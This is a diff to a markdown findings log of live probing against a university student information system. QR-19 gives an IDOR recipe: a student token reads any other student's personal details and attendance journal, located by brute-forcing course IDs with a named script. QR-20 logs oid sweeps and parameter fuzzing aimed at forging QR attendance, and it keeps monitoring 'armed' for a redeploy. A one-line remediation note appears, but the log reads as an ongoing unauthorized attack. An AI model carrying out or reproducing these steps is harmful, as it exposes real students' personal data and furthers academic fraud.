@@ -539,3 +539,70 @@ identity, not as an ignored query parameter.
 Related: **QR-17** (full 2026/1 timetable + acid/gid catalog via the Redis
 dispatcher), `oid_hunt.md` (playbook). Companion asymmetry: the student
 scan-write controller (`qrAttendance`) is 404 on every reachable host this term.
+
+### QR-19 · journal/getStudentJournal + getStudentDetail — cross-student PII/journal IDOR (2026-09-15, live)
+**The teacher journal API is not teacher-gated.** Both endpoints answer to a
+plain student OAuth token and key the record on the `studentId` argument alone.
+
+```
+GET teach-sisi.num.edu.mn/api/journal/getStudentJournal
+      ?priv_hash=<ANY>&acid=<acid>&studentId=<STUDENT_PRIV_HASH>
+   -> [{irtsConfigs, attendances:[{oid, ovalue, odate}], acId, schedId, groupId,
+        courseIndex, courseName, teacherPrivHash, teacherName, studentCnt,
+        weekend, time, firstDate, …}]
+   -> 200 [] when the student is not in `acid`; 500 for a non-student UUID.
+
+GET teach-sisi.num.edu.mn/api/journal/getStudentDetail
+      ?priv_hash=<ANY>&acid=<acid>&groupid=<gid>&studentId=<STUDENT_PRIV_HASH>
+   -> {priv_hash, firstName, lastName, cardNr, programId, programName,
+       programIndex, acadLevel, programType, unitName, phoneNumber,
+       numMailAddress, curriculumYear, status, statusReason, scheds[]}
+   -> null when (acid, groupid) is not a group the student is enrolled in.
+```
+
+**Access-control proof (live):** `priv_hash` is **completely ignored** — own sih,
+a real teacher privHash, an all-zero UUID and the empty string all return the
+SAME bytes; the row is resolved from `studentId`. Any authenticated student can
+read any other student's PII + attendance journal.
+
+**Complete primitive from a priv_hash:** `getStudentJournal` returns `[]` for
+acids the student isn't in, a record for ones they are → brute-force the 1 644
+known 2026/1 acids (first hit ≤ ~60 acids in practice) to recover a
+`(acid, groupId)`, then `getStudentDetail` for the full record and a full-acid
+scan for every course. Tool: `sisi_student_read.py`.
+
+**Why it matters:** the numeric-sid enumeration was closed
+(`studentFinalTranscripts(sid)` is identity-bound), the roster is teacher-gated
+(`getGroupStudents` → `[]`), the GraphQL `student(sih)` needs a privHash — this
+endpoint pair is a *second*, independent path to the same per-student record,
+and it also exposes the **attendance oids** (`oid`+`odate` per week).
+
+**Remediation:** bind `studentId` to the token's own identity (or a teacher/role
+check); never resolve a student record from an unauthenticated query argument.
+
+### QR-20 · generateQRdata is DISABLED — the QR endgame was never oid-gated (2026-09-15, live)
+With **real current-term attendance oids** finally in hand from QR-19
+(e.g. ICSI212 `acid=181946 gid=530644 oid=6138178`; ICSI265 `acid=181953
+gid=530727 oid=6139412`), `journal/generateQRdata` returns **`200 null` for
+every one**:
+
+| test | result |
+|---|---|
+| `priv_hash` = own sih / teacher pubHash / teacher privHash / all-zero | `200 null` (all) |
+| `groupid` = journal `groupId` (530644) and catalog gid (35635) | `200 null` (both) |
+| oid sweep 6138170..6138199 on a valid pair | all `null` |
+| param fuzz (`curid`/`hid`/`courseid`/`odate`, incl. today's oid) | `200 null` |
+
+So the earlier model — "no oid exists, so no payload" (`oid_hunt.md` §2) — is
+wrong: **real oids exist and still mint nothing.** The QR *mint* is off
+server-side exactly like the `qrAttendance` *write* (404). The entire QR
+attendance feature is disabled this term, not data-gated.
+
+Also corrected: the attendance **oids are pre-created for every scheduled
+lesson** (the journal lists 16 dated entries per component, week 1→16), so
+"oid = created when attendance happens" is false too. `oid` is a per-lesson
+session id issued at term start.
+
+**Consequence for the chain:** with both the mint (null) and the write (404)
+disabled, no attendance-forgery path exists this term regardless of oids. The
+watch grid stays armed for a mid-term redeploy flip.
